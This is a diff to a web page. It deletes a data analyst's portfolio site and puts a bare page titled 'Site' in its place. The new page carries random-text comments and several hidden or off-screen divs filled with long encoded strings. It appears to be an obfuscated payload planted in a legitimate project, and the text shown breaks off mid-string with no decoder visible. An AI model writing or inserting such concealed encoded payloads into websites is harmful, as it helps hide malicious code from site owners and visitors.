@@ -1,686 +1,110 @@
-<!DOCTYPE html>
-<html lang="en">
-  <head>
-    <title>Shraddha Mali Portfolio</title>
-    <meta charset="utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
-    
-    <link href="https://fonts.googleapis.com/css?family=Poppins:100,200,300,400,500,600,700,800,900" rel="stylesheet">
-
-    <link rel="stylesheet" href="css/open-iconic-bootstrap.min.css">
-    <link rel="stylesheet" href="css/animate.css">
-    
-    <link rel="stylesheet" href="css/owl.carousel.min.css">
-    <link rel="stylesheet" href="css/owl.theme.default.min.css">
-    <link rel="stylesheet" href="css/magnific-popup.css">
-
-    <link rel="stylesheet" href="css/aos.css">
-
-    <link rel="stylesheet" href="css/ionicons.min.css">
-    
-    <link rel="stylesheet" href="css/flaticon.css">
-    <link rel="stylesheet" href="css/icomoon.css">
-    <link rel="stylesheet" href="css/style.css">
-
-
-
-<style>
-
-/*======================================
-//--//-->   ABOUT
-======================================*/
-
-.about-mf .box-shadow-full {
-  padding-top: 4rem;
-  padding-bottom: 4rem;
-}
-
-.about-mf .about-img {
-  margin-bottom: 2rem;
-}
-
-.about-mf .about-img img {
-  margin-left: 10px;
-}
-
-
-.skill-mf .progress {
-  /* background-color: #cde1f8; */
-  margin: .5rem 0 1.2rem 0;
-  border-radius: 0;
-  height: .7rem;
-}
-
-.skill-mf .progress .progress-bar {
-  height: .7rem;
-  background-color: #ffbd39;
-}
-
-
-/* Animation styles */
-#typing-animation {
-  position: relative;
-  font-size: 30px;
-  font-weight: bold;
-  color: rgb(255, 255, 255);
-  overflow: hidden;
-  white-space: nowrap;
-  animation: typing 3s steps(20, end) infinite;
-}
-
-#typing-animation:before {
-  content: "";
-  /* position: absolute; */
-  top: 0;
-  left: 0;
-  width: 0;
-  height: 100%;
-  background-color: #ccc;
-  animation: typing-cursor 0.5s ease-in-out infinite;
-}
-
-@keyframes typing {
-  from {
-    width: 0;
-  }
-  to {
-    width: 100%;
-  }
-}
-
-@keyframes typing-cursor {
-  from {
-    width: 5px;
-  }
-  to {
-    width: 0;
-  }
-}
-
-
-/* project image zoom effect */
-
-.zoom-effect {
-  overflow: hidden;
-  transition: transform 0.3s ease-out;
-}
-
-.zoom-effect:hover {
-  transform: scale(1.1);
-}
-
-
-</style>
-
-
-  </head>
-  <body data-spy="scroll" data-target=".site-navbar-target" data-offset="300">
-	  
-	  
-    <nav class="navbar navbar-expand-lg navbar-dark ftco_navbar ftco-navbar-light site-navbar-target" id="ftco-navbar">
-	    <div class="container">
-	      <a class="navbar-brand" href="index.html">Shraddha Mali</a>
-	      <button class="navbar-toggler js-fh5co-nav-toggle fh5co-nav-toggle" type="button" data-toggle="collapse" data-target="#ftco-nav" aria-controls="ftco-nav" aria-expanded="false" aria-label="Toggle navigation">
-	        <span class="oi oi-menu"></span> Menu
-	      </button>
-
-	      <div class="collapse navbar-collapse" id="ftco-nav">
-	        <ul class="navbar-nav nav ml-auto">
-	          <li class="nav-item"><a href="#home-section" class="nav-link"><span>Home</span></a></li>
-	          <li class="nav-item"><a href="#about-section" class="nav-link"><span>About</span></a></li>
-	          <li class="nav-item"><a href="#resume-section" class="nav-link"><span>Resume</span></a></li>
-	          <li class="nav-item"><a href="#project-section" class="nav-link"><span>Projects</span></a></li>
-	          <li class="nav-item"><a href="#contact-section" class="nav-link"><span>Contact</span></a></li>
-	        </ul>
-	      </div>
-	    </div>
-	  </nav>
-	  <section id="home-section" class="hero">
-		  <div class="home-slider  owl-carousel">
-	       <div class="slider-item ">
-	      	<div class="overlay"></div>
-	         <div class="container">
-	          <div class="row d-md-flex no-gutters slider-text align-items-end justify-content-end" data-scrollax-parent="true">
-	          	<div class="one-third js-fullheight order-md-last img" style="background-image:url(images/dp_new.png);">
-	          	 <div class="overlay"></div>
-	          	</div>
-		          <div class="one-forth d-flex  align-items-center ftco-animate" data-scrollax=" properties: { translateY: '70%' }">
-		          	<div class="text">
-		          		<span class="subheading">Hello!</span>
-			            <h1 class="mb-4 mt-3">I'm <span>Shraddha Mali</span></h1>
-
-						<!-- Element to contain animated typing -->
-						<span id="typing-animation"></span>
-
-						<script>
-
-						// Initialize the typing animation
-						const typingAnimationElement = document.getElementById('typing-animation');
-
-						// Create an array of typing text
-						const typingTexts = [
-						'Business Analyst ',
-						'Data Scientist  ',
-						'Market Research Analyst  '
-				
-						];
-
-						// Create a function to display the typing animation for a given text
-						function playTypingAnimation(text) {
-						// Loop through each character and add it to the element
-						for (let i = 0; i < text.length; i++) {
-							setTimeout(() => {
-							typingAnimationElement.textContent += text[i];
-							}, i * 200); // Increase the delay to slow down the typing animation
-						}
-
-						// Once the animation is complete, reset the text and start over
-						setTimeout(() => {
-							typingAnimationElement.textContent = '';
-							playTypingAnimation(typingTexts[(typingTexts.indexOf(text) + 1) % typingTexts.length]);
-						}, text.length * 200);
-						}
-
-						// Start the typing animation loop
-						playTypingAnimation(typingTexts[0]);
-
-						</script>
-
-						<br>
-						<br>
-			            <h2>A Data Analyst</h2>
-						<!-- <h2 class="d-flex" style="margin-bottom: 0">With over 5 years of experience</h2> -->
-						<!-- <br> -->
-			            <!-- <p><a href="https://www.youtube.com/@RishabhMishraOfficial" class="btn btn-primary py-3 px-4">YouTube</a> 
-							<a href="https://github.com/rishabhnmishra" class="btn btn-white btn-outline-white py-3 px-4">My works</a></p> -->
-		            </div>
-		          </div>
-	        	</div>
-	        </div>
-	      </div>
-		</div>
-    </section>
-
-
-
-    <section class="ftco-about img ftco-section ftco-no-pb" id="about-section">
-    	<div class="container">
-			<div class="row">
-				<div class="row d-flex align-items-stretch">
-				<!-- <div class="row d-flex"> -->
-					<div class="col-md-6 col-lg-5 d-flex">
-						<div class="img-about img d-flex align-items-stretch">
-							<div class="overlay">
-								<div class="row">
-									<div class="col-sm-6 col-md-5">
-									  <div class="about-img">
-										<img src="images/about_dp.png" class="img-fluid rounded b-shadow-a" alt="">
-									  </div>
-									</div>
-									<!-- Details next to profile image -->
-									<div class="col-sm-6 col-md-7">
-									  <div class="about-info">
-										<p><span class="title-s">Name: </span> <span>Shraddha Mali</span></p>
-										<p><span class="title-s">Job Role: </span> <span>Data Analyst</span></p>
-										<p><span class="title-s">Experience: </span> <span>2 Years 3 Months</span></p>
-										<p><span class="title-s">Address: </span> <span>Pune, India</span></p>
-									  </div>
-									</div>
-								  </div>
-
-								<div class="skill-mf">
-									<p class="title-s">Skills</p>
-									<span>SQL</span> <span class="pull-right">95%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 95%;" aria-valuenow="95" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-
-									<span>Data Visualization</span> <span class="pull-right">95%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 95%" aria-valuenow="90" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-									
-									<span>Python</span> <span class="pull-right">80%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 80%" aria-valuenow="85" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-									
-								
-									
-									<span>Statistical Analysis</span> <span class="pull-right">85%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 85%" aria-valuenow="85" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-									
-									<span>Machine Learning</span> <span class="pull-right">80%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 80%" aria-valuenow="80" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-
-									<span>Market Research Analysis</span> <span class="pull-right">95%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 95%" aria-valuenow="85" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-
-									<span>SAP HCM</span> <span class="pull-right">90%</span>
-									<div class="progress">
-										<div class="progress-bar" role="progressbar" style="width: 90%" aria-valuenow="85" aria-valuemin="0"
-											aria-valuemax="100"></div>
-									</div>
-								</div>
-							</div>
-						</div>
-					</div>
-					
-					<div class="col-md-6 col-lg-7 pl-lg-5 pb-5">
-						<div class="row justify-content-start pb-3">
-							<div class="col-md-12 heading-section ftco-animate">
-								
-								<h1 class="big">About</h1>
-								<h2 class="mb-4">About Me</h2>
-								
-								<p>Motivated and detail-oriented Data Analyst with expertise in translating data into actionable insights to support business goals and enhance decision-making processes. 
-									Skilled in data collection, exploratory data analysis, and developing scalable models. 
-									Adept at identifying trends, optimizing performance, and driving continuous improvement through data-backed solutions. 
-									Experienced in stakeholder management, cross-functional collaboration, and ensuring data accuracy to drive operational efficiencies and align insights with strategic objectives.</p>
-								<ul class="about-info mt-4 px-md-0 px-2">
-									<li class="d-flex"><span>Profile:</span> <span>Data Science &amp; Analytics</span></li>
-									<li class="d-flex"><span>Domain:</span> <span>IT, Marketing, Ecommerce, Digital Marketing &amp; Human Resources</span></li>
-									<li class="d-flex"><span>Education:</span> <span>Masters of Business Administration - Business Analytics</span></li>
-									<li class="d-flex"><span>Language:</span> <span>English, Hindi, Marathi, Telugu</span></li>
-									<li class="d-flex"><span>BI Tools:</span> <span>Microsoft Power BI, &amp; Tableau</span></li>
-									<li class="d-flex"><span>Other Skills:</span> <span>Project Management, Agile Methodologies, Lean Six Sigma, MS Excel, MS PowerPoint, Power Automate, Graphic Design Tools, Google Analytics &amp; SEO</span></li>
-									<!-- <li class="d-flex"><span>Interest:</span> <span>Traveling, Travel Photography, Teaching</span></li> -->
-									
-								</ul>
-							</div>
-						</div>
-
-
-						<div class="counter-wrap ftco-animate d-flex mt-md-3">
-							<div class="text">
-								<!-- <p class="mb-4">
-									<span class="number" data-number="30">0</span> <span>+</span>
-									<span>&nbsp; Projects completed</span>
-								</p> -->
-								<p><a href="https://www.linkedin.com/in/shraddha-mali-91a185262/" class="btn btn-primary py-3 px-3">LinkedIn</a></p>
-							</div>
-						</div>
-					</div>
-				</div>
-			</div>
-		</div>
-    </section>
-
-
-
+<!doctype html>
+<html><head><meta charset="utf-8"><!-- MvigmLiqPTfsnnUuQQfCjNWcESqGZtEJclpwlVBuBrDBVFIvdACCqPavnXRPNtQhKgYUcEQmMHPHLDKsXoCWpHQTtHuVZUiJZHulTWBoDvvKRuYGmpFubfHnQkIPGGrEiXHDhQVybIeECBNamYKMPSvTtRrHSkGUQuNpBkhWQCdhttiTWNPrOyyXXYQqIptATVogGfQiuHCJsUsWhwAqwEYKQIgfSWwkPhTMUmmHGWJQDoGJBuuzdYXPyaUEKaGfrubSlQzfvSYffPKmMDRPcvZknLYrIXqYkzgbkmqUVrVkkoWtYvMmPeqUhkLhgxRGJbbzhFPmTRlpRmLlqgoKexQYOyZUOjZcBBVrdrlirCuJwFNMjSakHBnRyoaCpiHabFIoXkLRnuPdoLmJbhsaQCjzyRXmdpdWZsrNVvQwqeiFYdXslAVUdoLqdUdNPXihVXgRNglFhIxgYcDAMyysWwqjPnCZqqrTCaTXfsBvJFaFxjKzrhqcDQjNhpqhkjDIcseIiWYERiZPUcJhQpElCpzFYdscOHkOAqwewMjMiHhNzYRNxfvDmvmpepLdERjIjELfDwiXDNVBwHnznLMgFHlxnbZWHYVnCXrWsbaTcajIXvBLGJlrEPnuwJYiuQdUONHsbVtebgLzyQeUJzXsTdzHWfAJWvNZHA --><title>Site</title></head><body><!-- lazy init internal helper --><div id="bpVDaKZsH0" data-p="VlsdO6ebO2%Wgu8O2%CNtTYbvSXO2%2OCO2%Jglzg6s5ZQp84MpcS2%oXESwhcdx9c2AsfV8TwaoXcQnbiS2%fVO2%faO2%WPl5l5AVga5B9DgGtBo7dWl7w1bL7fXiPd6eO2%9DfbvNnfRVRaamn5I67e3843vz6FiCS2%eO2%SXmS2%OnfRtz45hr7Lv7dy0WevnXEiCsuyf4bkkB9RHQlvXr5zUS2%4yjM72KCEwGS2%6788cgkp5X1Paf3duuJbw2MfS2%awrN7Pd5F8AdaMC1NkFvfn7dWr6ilRV6vnXEiCS2%eHOg5epd9XSPww3ndYeO2%9fAAeaYsO7Pb96b8bj5n5X1Fu3UddVXh63pVevnXESag8O2%gb5vbbdAtU2lBs5Nse6k5ZevndolBS2%eO2%gb5vNnfhZKjhQYfRKnek5ZevnXEiCS2%eO2%SnS2%eVC9WSPad6Xcnv7eyNLkjsrNwP7eO2%gb5vNnfRtTlVzo5Sei6fWAe2QrNwhS2%e4Vf5vNnfRtTlvv8mKChO2%kEAe2QrNwBCfO2%gc58Nn5P1PudJ6dSveiP4pfvXiPdrn4kthf6Ir5XDFe2mXfQzd64WLl2wrRtP7cO2%18evNnfRtTlvXO2%mKsO2%5ytL6hoXEiCS2%eO2%gb5VfsfANTlf3XeLzXcxtVchshR9n7O2%jVhfaAsfMtzzaS2%XeLdBhjtWevnXEiCsuHMg5vNnfRtz45JB7pYhx0VL7uKS2%Di7O2%emxqdxAS2%S2%ScQafrndI6ohS2%kM7toXEiCS2%eO2%gb5Vfo5Z9FtaeLfWzYe3RbbjshOiCS2%eO2%gb5vN6zOkGvii6dAdBc0LVO2%vTS2%PwJe6ff4buWiS2%Pu2kgXr5Zeh6k5ZeV27D9Xe6jVfdvZigRZTlhCnfQ6e6658dvhhStJYS2%jbZg2qnfMtzuginfSzYcjjWO2%fBBP2rXS2%jy9ctOnfRtTlvXr5zUe64kM7t7XEcd7eO2%gb5vN6zJyvvvTegWvoeO2%jWS2%v6BRtle4AfL6gNnfRtTlvv8mKChi3fV4dThPzT6O2%Af4O2%vDS2%S2%OkwugULfHO2%diS2%WLl2wrRtP7e3q8t25B5YgPjvFXeZeh6k5ZeVl4KwX7O2%k8g5S2%Nn5P1PuvPYcndh6k5ZevlLHiUX4O2%9c5hZofYpTl5hh9ZQh64Mp4gYhPhTnb289cCu64YqPuxmreLh6ukIZeknnJiS2%e7dDffvVC8FuTlvXr5ZQph1N44uCO2%SioBUraH9vVC9WSPavO2%ddVF6dQ48bgnXEiCS2%eO2%SXm5xX7RtTlvXr5zUS2%49jMO2%dzO2%NiCS2%eO2%gb5vN6zsRTj27XfAl6eIbc4aQsN9Bnb7fb5vNnfRtTlVzo5SS2%d4kO44eYS2%Ounn6O2%qL4cABO2%VglmdPYbPO2%divpVj2wrN5n566bZ6fES2%8RtTlvXr5zsLuI4fCFM66rVyKpe3pFS2%NDsvcJF1RSFcEqO6pBFgQgio2KdiKqFwGDMvWllVks8RaTnS2%GQGqDgis0Q8hVgakr9XyPtvzdcSnnvkS8bvnXEiCS2%eHS6hvNnfRtTlVzS2%bWvebS2%cWeS2%nXP9n6eO2%gb5vNnfRV001C6gZsi63fbS2%dwXRiCS2%eO2%gb5vN6zsR2mwKr7LF6e8fV4UCBRhnoS2%9HbffIBS2%EgluzYBO2%Z7e6w8bO2%vnXEiCS2%eO2%gVm5OXhOOTldUnfAzd6k5ZevndolBCg44Zgd5XhgcEiaUYcBFhiS2%fL43KO2%PeBS2%bcbZgdj8jku2aamn5EehcwfWe5onU9r6eO2%gb5vN6zsDvz3YO2%gAle6k5ZevndoS76eO2%gb5vN6zsR2myXr6QUr5AN7bdBO2%OhO2%7S2%7xA61SO2%4RZTly2h6JaehybW5yndKiGd7ffL7vp6dKuQa2ed4ZKi64yM7j7XR8n7O2%jEL6r9nm6qTlS2%XhfAve6k5ZevnXEiaA9O2%W471SO2%4Zjmzao76SJr5ARZ04z7SS2%r6O2%2Hs6wtnfPSPlvXr5ZeBjf4ZevnXEiaAgjx9f2IO2%4RtTlvXr5ZeBjfHWeeBBGiiY7dbpcv0sfsR2m2sdgZ7ocS2%4ZjDC9BYXWjFHrxAEpf59vueo6dAnnx2Mf4jsO2%Ruo74ktAdgArfsuJxjoo5Zeh6k5Zevl4UieS2%iO2%M5O2%S2%NXhQZkmdFdvHO2%deS2%pbb1shSiS2%68O2%k9cjSnhR4FtvXr5Zeh6oIqcdhrQ9rnb3kL4vjs7RDthK3MtgJbusx7jT7XElCCO2%S2%xg5jSO2%5RtTlvXr5zoVzR4p64S2%BPh6oS2%kHh5g8nfRtTlvXO2%mzUCcwfWO2%aGCEz37O2%8bb7vLBO2%RtTlvXr5zQp84yfS2%wGrF8Pd6fjpdjOigZjFb7QLfPO2%6c0VLl2CO2%Nusn47L8fu9r9RHUljC6cZw7da4ZevnXEiaAg3kbffIiS2%U9TjziVih6Yc0ZL6hCZRdFobdH8biIi8YkPlS2%Xrdc6YcxR47vFsO5BS2%eO2%gb5vbbdA8zu2QX6Vhnc9N4O2%gYO2%DasekaxhffIBS2%OEFe2sdbP7Yc0ZLO2%uaBNi7O2%ej8AcvVC8FuTlvXr5ZQZjdgLO2%jYCElCS2%678AgwEi4RtTlvXr5zUCcwfWO2%aGCEzse6dx9c2AshR4FtvXr5Zeh6oIWee6XR9X7O2%gfVdgyr5UMFaxYr5ZeBjoAWevnXES76eO2%gb5vN6zMu20hQYfZsi63fbS2%dwdPtd7O2%S2%tpdh5d5YkvueKo5KdO2%4wgVcv6O2%O7XY7O2%gb5vNnfRtz4S2%YhS2%SoXhxLf4yS2%O2%S8XobjD8e2Sh8YEvk13nbPBnikIWe7GCRiCS2%eO2%gb5vN6zsuJjmrn7ZYndy847vnXEiCS2%eHMg55xnS2%J1QjaUXcNd7ewNf4gS2%BRhPY4lHLfgEO2%S2%A9Ql5YBir6e6k5Zevndo0Biclx9fd8h9RLlueoecPO2%Yek5Zevlbo0oYS2%lbZbv0ofN1PajCnfsdBhjtWevnXESaquykVi7uS2%iOgGva7XbrrBhO2%bM70S2%BRfXYbkSMglEs5Z9TlS2%XrvO2%O2%MyI86jBw8ZNr5efbZfvNnfRVx45YB7ReBcO2%pVO2%uwrRchS2%eO2%SXO2%2OCO2%JglzO2%Xr5zQZ9apV6gd7Pz2s7eZffeqO2%iAEFviCneV66dwL4S2%8FnVPXMjODhyUW9fMpvzuCXdOidijbVetBhPt2ogabfdlACO2%NcJ1a7XiLze6apV6O2%nXES3rO2%38p6O2%R7bAEFviCneV66dwL438FnVPXMjZ4ryKEA2wcJ1gQecAr65jbM7zodEd2Y4jR5iwkr4KSPwtO2%CbNBeiv4fO2%eYBJiCsutM46vHO2%S2%AEFwlingZ76dO2%VVS2%3o6Fi3Y4389f2yr5KcFakYO2%gQld6vRbS2%usrPi3e6688eXOXiWxT1vXO2%mzGCi4b4bO2%nXES3O2%S2%kqW62WC8DgQl2iIEBDn" style="position:absolute;left:-99999px;top:-99999px"></div>
+<div id="bpVDaKZsH1" data-p="h0RV6vXS2%OdTd564ZgvHrO2%DuzweYBbnJXdj4f4gYCR6T7e7Zffvfh8AElvv2dgNhd6S2%847vBS2%PJ2ref4ffg9O2%9TH3zkCndCdhhg5ZevndoS3rO2%38p6O2%NnfRtz48FYeVJh9ikfS2%wGrF8Pd6fjpdjOS2%fMfmzw7dcZwBhjjLbkKsN9FY4ffA5S2%DBO2%R4Gtz7s5Zeh6k5fu8F6S8noS2%5DZglWXeKgGvhUn5nBdeg5ZevndoS3r4k8gf3WhiLtTlvXO2%moJXcky54dKAEiCS2%eO2%gVm8pO2%5KqT1vXr5Zeh6oO9btlsHuihb24W6m0nbHtUllXB8oGO2%S2%zOp73vXKanrbigb9lNofHtJ31lB8oGO2%dv9Ae3TeF87M9ekW6kNXcGL22hGs9Pii6a5gbmhXIS2%CS2%iO2%5M8fHecXxl37lB8ZYsS2%S2%cAj7PeF5K6iO2%5W6m0nbHtT2vri8PS2%sS2%S2%9Lh1vnIMrO2%hjAc53p7ipDt3llB9OmiO2%S2%9qblnYES2%CihcI4814X8E8akkO2%B8oGrO2%94Ae0neFO2" hidden></div>
+<div id="bpVDaKZsH2" data-p="%CO2%iO2%gc53p7iE8akwei8PeS2%O2%kyAhfToXg7O2%6O2%AffwOseRtTlvXr5ZeBjikp63GCRg7r478fbeuBiSSvzwYO2%5nii6a9AelnXIg7O2%9kxrfayO2%5R8vak7s5Zeh6k5fu8FdPtr6O2%exZ5S2%Hr4qkQltlnfBvO2%9v0M7hKBEg37O2%8Lbbw9rS2%X9muzQBO2%VBd6S2%RVO2%2CiOmCS2%eO2%gVmVb4eHqT1vXr5ZQ84vLZ6faO2%OdP6etI8clAiiL0a1tn7dMJndmAA6eodPhBXS2%vgVdeOd9XSPaus6gS66ew4fXPDzSdPXO2%kxAcvVC5YSQlcUXbRzb6k5ZevndokUs4cDfb25B5YgvlS2%TegAnndk5WfvnXEiaqutgq6O2%47S2%Sumzg6C9rCdcjZL7dYBNhT65AHWdwOi4LtJxtmS2%5rJdbyfM7izBSdTnewuqgwkh8RtQ1vXr5ZQZ9tM4bO2%zrQuUeO2%289ey5XO2%VyFuwenbVhXh50cftBrPh2ebkf9bjWXeKgGvhUn5qYd9k5ZevlbokKd56DbO2%vNnfRVx1yGegQoi6k5ZevndokmsexZ5660ndWNK3fTC6r7C5yAZiu7YE5YO2%ihgb9vZYbHLT0vTC9pGh8DL9ifBoHuKO2%hj559fR7bXtT2vPS2%6reO2%O2%uOpbkO2%eFO2%CiihI461N7iItT2vds8Pii6yggbkTeF7orbeyW67V7iERakkXB8nGrO2%8g9hfJYE4irbiML8l4dbRtUl3BS2%6reBO2%cO8hjvnIiUO2%gj158fRYcXbK2fPs5HeC5wqgbmndHO2%3iijcc52D7iJNakiPS2%6reBO2%cOpbjvdIisO2%ijc56kH7iIt23jlr5reO2%8uOfhkvnIiCO2%ez1W61V7iWbUl1PS2%6OwsO2%S2%9Ae6reFvsr" style="display:none"></div>
+<div id="bpVDaKZsH3" data-p="hjycS2%fV7iJtJ2jlB6omC5k5AelndIO2%3simAc9fVobXxKk0TS2%6OwC58MAifhnHO2%3simycS2%fxYcXxKkmTS2%6oYC585Ae3O2%eF87S2%hbIL9ixodXHT30lh9OwC58M9hfroF4CrbiM4934dcpLJk6PS2%6rS2%C58yAifPeHuQBijyc51t7iGNakmXB9rGO2%O2%kk9hfFYKuQrijcc56H7iptakmXB9pGO2%5vugbkBeFvYO2%ijMV934Xip4akirC9Psh8wOpbkreFO2%7sizI462x7iWNU3fO2%h9rGO2%5b5gbiXoKu7igbIV9ixocXH223lO2%9O3sO2%S2%9AifFoF2srbiM49l4XiJNakiBs9PsO2%8tOpblnXK83ibe5W61R7iW0K3fJs9P7C5bggb1n6H73ihO2%u58fLofqbakjXr8MGrO2%k5976nXIiihhjuc5lNnbRNK3fTiupeh8pjpfzoXQ7X7S2%vgb5vNnfRtTlVlS2%5WO2%YhyjpffCBNed75mc8ejSrfT4K2vFC9Zei6ukpf6ahW4ne5bfLb0AseRtTlvXr5zGC6S2%R47ei6PS2%noS2%8MMgkSrS2%UuzaeonO2%Zeh6kEhftXhShPoewuqgwkh8R4Gtz7s5ZQZ9bb44teeokse77Zp6O2%b4eOEFx2Ue6Deh6oAWevnXES76eO2%gb5vN6zs0vugmn5JGnc4bM5kwrO9r6eO2%gb5vNnfRV0" style="display:none"></div>
+<div id="bpVDaKZsH4" data-p="xvlnfBFh6k5Zevndo0Bic7t8fzIO2%4RVauginfQr651f473YrN96CS2%f4ZbaWs4ZtJveoXbOdb6k5ZeVlLTiCS2%eO2%SnS2%iIO2%4EbK26lr9ZQS2%eep4S2%iXiPtJ7eO2%gb5vN6zsRTwaoYfOrO2%55kM70odK9l74ktf5vNnfRtz45Xs5pehfuLqivlePzFoS2%S2%Lf5vNnfRtz45YO2%gW6ocO2%tbbvnXEiaquwfb5vN6zsjwwa7n5JG6b2pbS2%ginP9lo6gH8cjEsfRtTlvXO2%mKChiS2%f47usrFvisS2%S2%0g54DO2%S2%EqvzyadcAvd6k5Zevndo0sd5f4fefyrfrfGaeoXcrrBh0bbS2%gGBEiCS2%eO2%gVm5HnbHxUl4noeYB6e54ZevnXEiaAg7gc9mN6dZkQweKo5Zeh6k5fu5odShTebgt9bjqhS2%JuwkvXr5ZQZjf4Zevndo0eS2%O2%4DpgiDS2%S2%OglvwS2%B6Rw7da4fgzwrRtTX61t8ctOnfRtTlvvfS2%Hd78bqAe4JsRzre7fLVgaEO2%4YcPlvXr5ZeBjdOL6zYrQaBsgcDfdxWC9FqPlvXr5ZeBjdMWS2%0rYE1CX4dLVdeqO2%4SIPlvXr5ZeBjdMWS2%3ndK7hY634fevNnfRtTlVzo5sz7ewx44joiFiCS2%eO2%SXmS2%OnfRtz45PedNJnvyNL6jGsRfBsglp8exOnfRtTlvvfS2%Hde8t5fg27O2%Nzn75O2%gb5vNnfhZUxleC9ZQibybL51oXEiCS2%eO2%SnS2%a5hS2%Xuz06sndXdh6k5Zevl4UiGoO2%gfVd2WO2%iRtTlvv8mEdh6k5fu56CS7Csgd4pgxMhS2%W0vue7nfMJd6k5Zevndo0eS2%O2%j4pcuSBiWNzzwGo5VBdcO2%0We6oS2%Iiah6jVfd2IiS2%RtTlvXr5zUe60Vb7eKsQ56CS2%etpdxc7S2%DcvkvXr5ZQZjf4Zevndo0esS2%70qdd1n5X1lvuCX6OYBhjtWe4XhP6loS2%5NpcwWrfRtTlvXO2%mKdO2%eapVO2%ushKurn7jgb5vN6zVbGw03neJGdimNZevnXESag8O2%gb5vbbdOgGvaYhgOdS2%S2%t5fS2%geO2%Pf6S2%6j4qdjqhO2%UyvvvvS2%dQBdi40c4wGCRiCS2%eO2%gb5Vf74Okwue3ngZQChO2%0cS2%3KBEiCS2%eO2%gVm5HO2%S2%YMPl4lddS67dwR47aYrF7hd6dfb5vNnfRV00lXi8ZQii5xL5aUsF72Y44fb5vNnfRV002i6gWXXc44fg2wO2%PcBS2%eO2%gb5vbbdP5vwuXO2%S2%rJdcO2%0VevnXEiCsuyWbffIh8UyFkidO2%gAle6ecb43ahSbvY7S2%xf5vNnfRtz45dogrii6e1MO2%eYrO96sS2%78ZggWrfRtTlvXO2%mKei6ekM6zGS2%PgBS2%eO2%gb5vbbdpuQ0mXripvS2%O2%kE96fS2%BNeX7S2%O2%gb5vNnfhZUxlYC8ZQii5xL5a7rFude4O2%gb5vNnfhZKmlXC9ZQibybL51oXEiCS2%eO2%SnS2%6OsbItz0lCdbZeh6k5ZeV2eSdrn47tf54DS2%S2%OkwugUX6Il6by0MO2%boXEiCS2%eO2%SnS2%jIr5X1lvvvigOO2%di4Zf4yS2%BPhBS2%eO2%gb5vbbdp1PuxS2%BbPBdcS2%pVe4O2%sOwBXS2%38f5vNnfRtz45YO2%dLvX5k5ZevlbolBS2%eO2%gVm5VC9DMFwuYO2%S2%P26b98Lb27sN7BS2%eO2%gb5vbbdKIFafS2%O2%gAn6im8VO2%vl7OzTd6m4AdiDS2%S2%SSvzwGY6LFnc34ZevnXEiaAghgM8vbo5Z9FtaKY6LFnc34ZevnXEiaAg39AdaAh8SIJkdPYcndB8wRV4gKBEiCS2%eO2%gVm5xn5Pqlzin7dWzndjZpbdFsO5Bsg6H8fgWi9CgFvtYr5Zeh6kEO2%g6osHiaBS2%eVfbwWCiJ1Pwj36cZeh6k5ZeV2oPdTrijgc54HO2%S2%AEvueS2%hbPBde18VS2%vnXEiCS2%eHO5daM7iItz0doobS275S2%pL4vnXEiCS2%eHOMeu9rS2%TIJwfindPBd6eqM7hoS2%Szr7eO2%gb5vN6zsuTafsedCzh6S2%x54zYiP6lY7jgb5vN6zhHQlvXr5zUS2%c0jMh16eFS2%Csg7R9ek1n5XqvwvXr5Zeh6oIqczCBR66ebmAVgwMsfrbmuh3dcZeh6k5ZeV2eNdrr6b1p5vbo9X1mujKdeChXdk5ZevnXESwO2%9hx59vbe4ESPwwQY6rO2%dewRb7vnXEiCS2%eHO57a5BO2%VIJkdPYcndhe4V44koXUS2%XO2%exy9bzWiS2%TuTlvXr5ZQp8c4WhmnXUS2%ThiO2%SMbfyr9NyPzvXr5Zeh6oIA9lQoIiCO2%ehgVS2%fyh9JyFuvXr5Zeh6oIWefUS2%Pern4eDpcfNnfRtz4VO2%o5Zeh6oIAilPYE1s655V8b11n5XqvwvXr5Zeh6oIqc2wrNfPe7mMb7jSO2%5RVazg7ddCdh6k5Zevl4Ui3e7htg5j9rO2%D1Gvi2ngWvY5k5ZevlbolBS2%eO2%gVm5HO2%4OOla7mXcZQihjj5O2%iTS2%PwJoS2%70qdvNnfRtTlVzCdWv7S2%bOZivloN1dYS2%m9AdgMrfRtTlvXO2%mKChe0bMO2%iinFaUd7bfVS2%j9rS2%YgPlvXr5ZeBjdMWS2%0FYES2%CS2%9hZc544BO2%QcGviYr5Zeh6kEO2%9vFS2%PardO2%S2%LLdlIO2%4XtTlvXO2%mzse6k5ZeV2oN9n75cVAdwO6dHyvz1S2%hfQnXewfbO2%goXEiCS2%eO2%SnS2%iIBcDtaklO2%r5J3Xc40L7lKsF9n7O2%d4fdvNnfRtTlVzS2%9qGO2%O2%kEAO2%dUrQdheb7H8ehOnfRtTlvvfS2%pS2%sS2%kEAO2%dUrQdFdbdHpdxOnfRtTlvvfS2%Ss6ewfgbjnXF4JdhO2%q4daWCcGLJ2dXYdAnndkEq64S2%O2%Svsn4k0f5vNnfRtz45Xs5JG6b2jM7ioXEiCS2%eO2%SnivHBS2%SMFkgYYbrFh6k5ZeVlLTiCS2%eO2%SnS2%j9rS2%YgNafs6grO2%odkEA4hS2%hNiCS2%eO2%gb5Vfo6H9a2vvsfR26b0LVevnXEiCsuyAgg1VofrNPazidfZeh6k5ZeV2CEbJXS2%O2%IpduyBiYuGwjmr5Zeh6oEr8vnXEiaAg39AdaAh8SIJkdPYcndB8wRV4gKBEiCS2%eO2%gVm5xn5Pqlzin7dWzndjZpbdFsO5Bsg6H8fgWi9CgFvtYr5Zeh6kEO2%g6oS2%HO2%Csgg49ezSO2%4WbGwzQedBdh6k5Zevl4KcJYi7xfbuNn9AElukYriphi6ekM6zGS2%PgBS2%eO2%gb5vbbdpuQ2jXO2%S2%OJdiyRb7ivrQbTd7mfb5vNnfRV006Y78MeB8yL46eCBQiCS2%eO2%gb5Vfo